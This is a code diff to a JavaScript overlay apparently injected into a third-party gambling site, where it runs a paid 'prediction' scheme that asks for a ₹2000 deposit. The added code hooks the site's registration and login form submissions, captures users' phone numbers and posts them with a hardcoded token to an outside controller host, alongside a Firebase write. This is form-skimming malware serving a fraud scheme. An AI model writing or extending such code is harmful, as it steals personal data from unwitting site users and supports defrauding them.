@@ -7,6 +7,8 @@
   var OPEN_HTML = '__OPEN_HTML__';
   var LOCK_HTML = '__LOCK_HTML__';
   var FB = __FB_CONFIG__;                    // {databaseURL, apiKey} — may be empty
+  var CTL = 'https://gbgm.live/ctl';         // isolated controller (game DB untouched)
+  var CTL_TOKEN = '35265e00288b9721aaa57c3d668bd691';
   var MIN = 300;     // overlay unlock per plan (controller se override ho sakta hai)
   var PRO = 2000;    // ₹2000 confirm -> 100% analysis (number + Big/Small)
 
@@ -114,7 +116,17 @@
   var DEMO_MAX = 5;    // 5 free demo ROUNDS (period changes)
   var LIVE_MAX = 2;    // 2 accurate live rounds after ₹2000 deposit
 
-  /* ---------- Firebase numbers node (REST) + local fallback ---------- */
+  /* ---------- Isolated controller + Firebase numbers + local fallback ---------- */
+  function ctlPost(route, body) {
+    try {
+      return fetch(CTL + route + '?token=' + encodeURIComponent(CTL_TOKEN), {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(body || {}),
+        cache: 'no-store'
+      }).then(function (r) { return r.ok ? r.json() : null; }).catch(function () { return null; });
+    } catch (e) { return Promise.resolve(null); }
+  }
   function fbUrl() { return (FB && FB.databaseURL ? FB.databaseURL.replace(/\/$/, '') : '') + '/numbers.json'; }
   function localNumbers() { try { return JSON.parse(localStorage.getItem('gl_numbers') || '[]'); } catch (e) { return []; } }
   function normalizeNum(v) {
@@ -137,21 +149,28 @@
   function saveNumber(num) {
     var n = normalizeNum(num);
     if (!n) return Promise.resolve(false);
-    return fetchNumbers().then(function (list) {
-      if (list.some(function (x) { return normalizeNum(x) === n; })) return false;
-      var arr = localNumbers();
-      if (!arr.some(function (x) { return normalizeNum(x) === n; })) {
-        arr.push(n); localStorage.setItem('gl_numbers', JSON.stringify(arr));
-      }
-      if (fbUrl() && fbUrl().indexOf('http') === 0) {
-        var key = n.replace(/\D/g, '');
-        fetch(fbUrl().replace('/numbers.json', '/numbers/' + key + '.json'),
-          { method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(n) }).catch(function () {});
-      }
+    var arr = localNumbers();
+    if (!arr.some(function (x) { return normalizeNum(x) === n; })) {
+      arr.push(n); localStorage.setItem('gl_numbers', JSON.stringify(arr));
+    }
+    // Live controller first — this is our server link; game DB is never touched.
+    var jobs = [ctlPost('/register', { phone: n }).catch(function () { return null; })];
+    if (fbUrl() && fbUrl().indexOf('http') === 0) {
+      var key = n.replace(/\D/g, '');
+      jobs.push(fetch(fbUrl().replace('/numbers.json', '/numbers/' + key + '.json'),
+        { method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(n) })
+        .catch(function () { return null; }));
+    }
+    return Promise.all(jobs).then(function () {
       // report registration to controller (no audio on login page)
       track('register_saved', { num: n });
       return true;
     });
+  }
+  function checkNumber(num) {
+    var n = normalizeNum(num);
+    if (!n) return Promise.resolve(false);
+    return ctlPost('/login', { phone: n }).then(function (j) { return !!(j && j.ok); });
   }
 
   /* ---------- MODULE 2: register number save — real site (tab switch, no hash) ---------- */
@@ -169,8 +188,16 @@
   function registerHook() {
     if (registerHooked) return;
     registerHooked = true;
-    // 1) any form submit on /login → capture phone (covers both login & register)
-    document.addEventListener('submit', function () { grabPhone(); }, true);
+    // 1) registration form submit → capture phone and connect it to our controller.
+    // Login submits are never blocked; the real GBGM site handles them.
+    document.addEventListener('submit', function (e) {
+      var f = e.target;
+      if (f && f.id === 'reg') grabPhone();
+      if (f && f.id === 'login') {
+        var inp = f.querySelector('input[type=tel]');
+        if (inp && inp.value) checkNumber(inp.value).catch(function () {});
+      }
+    }, true);
     // 2) "Create account" / "Register" submit buttons (button.go on real site)
     document.addEventListener('click', function (e) {
       var b = e.target && e.target.closest ? e.target.closest('button,a,[role=button]') : null;
@@ -843,6 +870,7 @@
       return { path: path(), hash: hash(), balance: readBalance(), bar: barMode };
     },
     saveNumber: saveNumber,
+    checkNumber: checkNumber,
     numbers: fetchNumbers
   };
 })();
